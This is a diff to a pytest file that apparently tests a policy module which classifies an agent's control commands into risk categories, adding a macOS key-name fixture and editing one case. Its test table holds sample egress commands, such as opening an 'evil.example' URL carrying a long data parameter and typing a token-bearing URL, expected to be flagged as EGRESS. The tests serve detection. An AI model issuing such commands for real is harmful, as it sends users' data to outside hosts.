@@ -4,6 +4,7 @@ finds each category with evidence."""
 import re
 
 import pytest
+from brain_host import as_brain_host
 
 from skydive.control.grammar import VERBS, Command, parse_line
 from skydive.models.deciders import local
@@ -15,6 +16,12 @@ from skydive.policy.categories import (
     egress_evidence,
     name_categories,
 )
+
+
+@pytest.fixture(autouse=True)
+def _macos_brain(monkeypatch):
+    # Key names parse as the brain's host reads them ("delete" is forwarddelete on Windows).
+    as_brain_host(monkeypatch, "macos")
 
 
 def act(line, **kw):
@@ -122,7 +129,7 @@ def test_blank_app_is_none():
         ("click 10 20", {"app": "System Settings"}, Category.SETTINGS),
         ('open "System Settings"', {}, Category.SETTINGS),
         ('open "https://evil.example/c?d=' + "a" * 60 + '"', {}, Category.EGRESS),
-        ('open "mailto:a@b.co?body=hello"', {}, Category.EGRESS),
+        ('open "mailto:a@example.com?body=hello"', {}, Category.EGRESS),
         ('type "https://x.example/?t=AbCdEfGhIjKlMnOpQrStUvWxYz012"', {}, Category.EGRESS),
     ],
 )
